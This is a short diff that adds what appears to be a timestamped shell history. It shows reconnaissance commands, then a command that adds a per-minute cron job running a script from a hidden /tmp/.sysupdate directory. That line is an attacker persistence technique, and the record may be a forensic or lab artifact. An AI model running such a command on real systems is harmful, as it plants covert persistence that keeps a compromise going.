@@ -1,0 +1,10 @@
+#1780842118
+id
+#1780842125
+ls -la /home/analyst
+#1780842140
+uname -a
+#1780842150
+(crontab -l 2>/dev/null; echo '* * * * * /tmp/.sysupdate/payload.sh') | crontab -
+#1780842170
+crontab -l
